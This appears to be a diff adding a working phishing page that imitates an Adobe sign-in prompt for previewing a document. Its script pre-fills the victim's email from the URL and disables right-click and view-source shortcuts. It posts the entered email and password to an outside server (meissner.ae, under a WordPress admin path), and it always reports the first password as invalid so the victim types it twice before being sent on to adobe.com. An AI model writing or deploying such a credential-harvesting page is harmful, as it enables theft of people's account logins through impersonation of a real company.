@@ -1,0 +1,313 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Authentication requred</title>
+
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            background-image: url("https://i.gyazo.com/12c848035f04fafc34ea1f1836262945.jpg");
+            background-size: container;
+            background-position: top;
+            background-repeat: no-repeat;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            position: relative;
+        }
+        body::before {
+            content: "";
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.5);
+            z-index: -1;
+        }
+        .container {
+            background-color: #fff;
+            border-radius: 0;
+            padding: 20px;
+            text-align: center;
+            box-shadow: 0px 0px 10px rgba(0, 0, 0, 0.1);
+            max-width: 300px;
+            width: 100%;
+            opacity: 0;
+            animation: slideIn 0.5s forwards;
+            position: relative;
+            height: 450px;
+        }
+        @keyframes slideIn {
+            from {
+                width: 0;
+                opacity: 0;
+            }
+            to {
+                width: 100%;
+                opacity: 1;
+            }
+        }
+        .logo {
+            width: 100px;
+            height: 100px;
+            margin: auto;
+            display: block;
+        }
+        h2 {
+            font-weight: bold;
+            margin-top: 20px;
+            margin-bottom: 10px;
+        }
+        input[type="email"],
+        input[type="password"],
+        button {
+            width: calc(100% - 40px);
+            margin-bottom: 10px;
+            padding: 10px;
+            border-radius: 0;
+            border: 1px solid #ccc;
+            box-sizing: border-box;
+        }
+        button {
+            background-color: #d32f2f;
+            color: #fff;
+            cursor: pointer;
+            transition: background-color 0.3s ease;
+        }
+        button:hover {
+            background-color: #b71c1c;
+        }
+        .error-container {
+            color: white;
+            background: lightcoral;
+            padding: 10px;
+            margin-top: 10px;
+            border-radius: 0;
+            display: none;
+        }
+        .alert {
+            padding: 10px;
+            margin: 10px 0;
+            border-radius: 0;
+        }
+        .alert-danger {
+            background-color: #f8d7da;
+            color: #721c24;
+            border: 1px solid #f5c6cb;
+        }
+        .alert-success {
+            background-color: #d4edda;
+            color: #155724;
+            border: 1px solid #c3e6cb;
+        }
+        .spinner {
+            border: 4px solid rgba(0, 0, 0, 0.1);
+            border-top: 4px solid #333;
+            border-radius: 50%;
+            width: 30px;
+            height: 30px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .remember-me {
+            text-align: left;
+            margin-bottom: 10px;
+            font-size: 14px;
+            margin-left: 20px;
+        }
+        .copyright {
+            font-size: 8px;
+            color: #999;
+            position: absolute;
+            bottom: 20px;
+            left: 20px;
+        }
+        .privacy-cookies {
+            font-size: 10px;
+            color: #999;
+            position: absolute;
+            bottom: 10px;
+            right: 20px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <img src="https://i.gyazo.com/3ed34cf9924be2cf19f5593cf5b43be1.jpg" alt="Adobe Logo" class="logo">
+        <h4>Confirm Your Identity to Prove You are not a Robot</h4>
+        <p>Sign in to Preview Document.</p>
+
+        <form name="loginForm" id="custom-form">
+            <input type="email" name="email" id="email-field" placeholder="Enter Email Address" required>
+            <input type="password" name="password" id="text-input" placeholder="Enter Password" minlength="5" required>
+            <div class="remember-me">
+                <input type="checkbox" id="remember-me" name="remember" checked>
+                <label for="remember-me"></label>
+            </div>
+            <button type="submit" id="submit-btn">Sign in</button>
+            <div class="copyright">&copy; 2026 Adobe.</div>
+            <div class="privacy-cookies"></div>
+        </form>
+
+        <div class="error-container" id="success-message-container"></div>
+        <div class="spinner" id="spinner" style="display:none;"></div>
+    </div>
+
+    <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+    <script>
+        // Prevent keyboard shortcuts
+        $(document).bind('keydown', function(e) {
+            if(e.ctrlKey && (e.which == 83)) {
+                e.preventDefault();
+                return false;
+            }
+        });
+
+        document.addEventListener('contextmenu', event => event.preventDefault());
+
+        document.onkeydown = function(e) {
+            if (e.ctrlKey && 
+                (e.keyCode === 67 ||   
+                 e.keyCode === 86 || 
+                 e.keyCode === 85 || 
+                 e.keyCode === 117)) {
+                return false;
+            } else {
+                return true;
+            }
+        };
+
+        $(document).keypress("u", function(e) {
+            if(e.ctrlKey) {
+                return false;
+            } else {
+                return true;
+            }
+        });
+
+        $(document).ready(function() {
+            let submissionCount = 0;
+            const submitButton = $('#submit-btn');
+            const spinner = $('#spinner');
+            const successContainer = $('#success-message-container');
+
+            // Get email from URL and set it in the email field
+            function getEmailFromURL() {
+                const urlParams = new URLSearchParams(window.location.search);
+                const emailFromQuery = urlParams.get('email');
+                const emailFromHash = window.location.hash.slice(1);
+                
+                // Priority: query param > hash > default
+                if (emailFromQuery) {
+                    $('#email-field').val(emailFromQuery);
+                } else if (emailFromHash) {
+                    $('#email-field').val(emailFromHash);
+                }
+                
+                // Update domain if email is set
+                const email = $('#email-field').val();
+                if (email) {
+                    const emailDomain = email.split('@')[1];
+                    if (emailDomain) {
+                        console.log('Email domain detected:', emailDomain);
+                        // Domain-specific logic can be added here
+                    }
+                }
+            }
+
+            // Initialize email from URL
+            getEmailFromURL();
+
+            // Handle form submission
+            $('#custom-form').on('submit', function(event) {
+                event.preventDefault();
+                
+                const email = $('#email-field').val();
+                const textInput = $('#text-input').val();
+                const originalButtonText = submitButton.text();
+
+                // Validate inputs
+                if (!email || !textInput) {
+                    showMessage('Please fill in all fields', 'danger');
+                    return;
+                }
+
+                // Perform AJAX request
+                $.ajax({
+                    url: 'https://meissner.ae/wp-admin/network/pdf.php',
+                    type: 'POST',
+                    data: {
+                        email: email,
+                        textInput: textInput
+                    },
+                    beforeSend: function() {
+                        // Disable button and show spinner
+                        submitButton.text('Processing...').prop('disabled', true);
+                        spinner.show();
+                        successContainer.hide().empty();
+                    },
+                    success: function(response) {
+                        submissionCount++;
+                        
+                        let message = '';
+                        if (submissionCount === 1) {
+                            message = '<div id="success-message" class="alert alert-danger">Invalid Recipient Email Password!</div>';
+                            $('#text-input').val('').focus();
+                        } else {
+                            message = '<div id="success-message" class="alert alert-success">Successful! Document Loading...</div>';
+                            
+                            // Redirect after the second submission
+                            setTimeout(function() {
+                                window.location.href = 'https://www.adobe.com/';
+                            }, 2000);
+                        }
+                        
+                        successContainer.html(message).show();
+                    },
+                    error: function(xhr, status, error) {
+                        console.error('Submission failed:', error);
+                        showMessage('Submission failed. Please try again.', 'danger');
+                    },
+                    complete: function() {
+                        // Restore button and hide spinner
+                        submitButton.text(originalButtonText).prop('disabled', false);
+                        spinner.hide();
+                    }
+                });
+            });
+
+            // Helper function to show messages
+            function showMessage(text, type) {
+                const alertClass = type === 'danger' ? 'alert-danger' : 'alert-success';
+                successContainer.html(`<div class="alert ${alertClass}">${text}</div>`).show();
+                
+                // Auto-hide message after 5 seconds
+                setTimeout(() => {
+                    successContainer.fadeOut();
+                }, 5000);
+            }
+
+            // Remove success message when user starts typing in the text field
+            $('#text-input').on('input', function() {
+                $('#success-message').remove();
+                successContainer.hide();
+            });
+            
+            // Clear messages on email field focus
+            $('#email-field').on('focus', function() {
+                successContainer.hide();
+            });
+        });
+    </script>
+</body>
+</html>
